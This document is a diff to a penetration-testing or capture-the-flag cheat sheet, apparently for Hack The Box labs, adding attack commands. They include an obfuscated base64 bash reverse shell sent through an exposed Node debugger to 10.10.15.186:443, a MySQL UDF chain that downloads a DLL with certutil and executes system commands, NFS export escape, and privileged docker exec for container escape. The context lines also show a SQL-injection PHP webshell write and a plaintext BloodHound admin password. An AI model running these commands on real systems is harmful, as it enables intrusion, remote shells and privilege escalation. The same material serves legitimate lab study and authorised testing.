@@ -87,6 +87,7 @@ Get-ScheduledTask | where {$_.TaskPath -notlike "\Microsoft*"}| select TaskName,
 ipconfig /all  # And maybe `route print`
 cat C:\Users\*\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt  # PowerShell history -> found with (Get-PSReadlineOption).HistorySavePath
 gci Env:  # `set` in cmd.exe
+ls -Fo 'C:\'
 dir 'C:\'
 dir 'C:\Program Files'  # Look for custom software, their versions, and configs
 dir 'C:\Program Files (x86)'
@@ -525,7 +526,7 @@ Data collection and ingestion
 bloodhound-cli config
 bloodhound-cli containers up
 bloodhound-ce-python -d $dom -u $user -p $pass -dc $dc.$dom --zip -c All -ns $ip
-firefox http://127.0.0.1:8080/ui/administration/file-ingest
+firefox http://127.0.0.1:8080/ui/administration/file-ingest  # admin:KaliLocalBl00dHoundPassword#
 firefox http://127.0.0.1:8080/ui/explore  # Search from your owned user
 
 # Alternative with SharpHound.exe
@@ -674,6 +675,7 @@ gobuster dns --domain dom.htb -w /usr/share/seclists/Discovery/DNS/subdomains-to
 
 # Directory brute-forcing
 feroxbuster --url http://$ip --wordlist /usr/share/wordlists/dirb/big.txt -x txt
+feroxbuster --url http://$ip --wordlist /usr/share/wordlists/dirb/big.txt -x txt --dont-extract-links 
 
 # Fuzzing for certain files or query parameters
 ffuf -u 'http//$ip/page?file=FUZZ' -w ./custom_wordlist.txt -e .txt
@@ -818,6 +820,14 @@ python3 cve-2019-9193.py -i $ip -p 5437 -c whoami -U postgres -P postgres
 ```bash
 showmount -e $ip
 sudo mount -t nfs $ip:/path/from/showmount ./mnt_nfs
+
+# NFSWolf (cargo install nfswolf) analysis
+## Recon
+nfswolf scan $ip
+nfswolf analyze --json results.json $ip
+## Exported share escape through NFS root filesystem file handle generation
+nxc nfs $ip --ls '/'
+nfswolf escape $ip:/path/from/showmount
 ```
 
 ## SMTP (25, 587)
@@ -931,11 +941,20 @@ finger-user-enum.pl -U users.txt -t $ip | grep Login # User enum
 rpcinfo $ip
 ```
 
+## Node debugger (9229)
+
+```bash
+node inspect $ip:9229
+debug> exec("process.mainModule.require('child_process').exec('echo L2Jpbi9iYXNoIC1jICdiYXNoIC1pID4mIC9kZXYvdGNwLzEwLjEwLjE1LjE4Ni80NDMgMD4mMSc= | base64 -d | bash')")
+```
+
 ## Misc ports
 ### 3000
+
 Often HTTP, can be RubyOnRails HTTP server
 
 ### 3573
+
 HP Power Manager
 ```bash
 # HP Power Manager buffer overflow exploit
@@ -945,6 +964,7 @@ python3 hp_pm_exploit_p3.py $ip 80 443
 ```
 
 ### 8021
+
 FreeSWITCH
 
 ### 8090
@@ -1029,6 +1049,20 @@ a' AND IF (1=1, sleep(3),'false') -- //      # Sleep 3s if the query was success
 a' UNION SELECT "<?php system($_GET['cmd']);?>", null, null, null, null INTO OUTFILE "/var/www/html/revy.php" -- //
 ```
 
+MySQL root user UDF command execution
+
+```bash
+# Windows
+## Prepare file locally
+cp  /usr/share/metasploit-framework/data/exploits/mysql/lib_mysqludf_sys_64.dll .
+## Upload UDF file to the right path on the target
+certutil -urlcache -split -f http://$(lhost)/lib_mysqludf_sys_64.dll  "C:\\MySQL\\lib\\plugin\\lib_mysqludf_sys_64.dll"
+## Create function and execute commands
+$pass = "somePassword"
+mysql -u root -p"$pass" -e "CREATE FUNCTION sys_eval RETURNS STRING SONAME 'lib_mysqludf_sys_64.dll';"
+mysql -u root -p"$pass" -e "SELECT sys_eval('whoami');"
+```
+
 ## PostgreSQL
 ```bash
 psql -h $ip -p 5432 -U postgres -d $db_name
@@ -1104,6 +1138,7 @@ MSSQL injection
 ```bash
 sqlite3 dbname.db
 .tables
+pragma table_info($tableName);
 SELECT * from table;
 ```
 
@@ -1508,6 +1543,7 @@ echo $$  # Get PID from session 1
 pkttyagent --process $pid_from_session_one
 pkexec "/bin/sh"
 ```
+
 # Windows exploits
 ## AlwaysInstallElevated
 ```bash
@@ -1978,12 +2014,23 @@ hashid 'hash_string'
 
 ## Container escapes
 Enum
+
 ```bash
 cat /proc/1/mounts  # Find `device / fs_type ...` -> then `mount device /mnt/host`
 find / -name "*docker*"
 uname -a  # Look for kernel exploits since containers share the hosts' kernel
 cat /etc/hosts
 cat /proc/*/environ
+
+# Docker command reference
+ps auxww | grep -i docker  # Look for container IDs or names, or guess a name
+sudo docker exec -it --user root --privileged $containerIdOrName /bin/bash  # Shell as root
+
+# Mount 
+mount  # Show devices before going into a container
+sudo docker exec -it --user root --privileged $containerIdOrName /bin/bash
+mkdir fs
+mount /dev/sda
 ```
 
 ## Mountable drives/images
@@ -2378,8 +2425,15 @@ tshark -r cap.pcap -T fields -e data
 tshark -r cap.pcap -T fields -e icmp.data
 tshark -r cap.pcap -T fields -e tcp.payload
 
+# Filter out boring TCP content
+tshark -r cap.pcap -Y '!(tcp && tcp.len == 0)'
+
 # Disable decoding heuristics for a given protocol to extract data for other protos
 tshark -r cap.pcap -T fields -e data --disable-heuristic $protocol
+
+# Filter for certain network protocols and content
+tshark -r cap.pcap -Y 'http.request.method == "GET"'
+tshark -r cap.pcap -Y "tcp.port == 27017 and tcp.len > 0"
 ```
 
 ## Disk image investigation
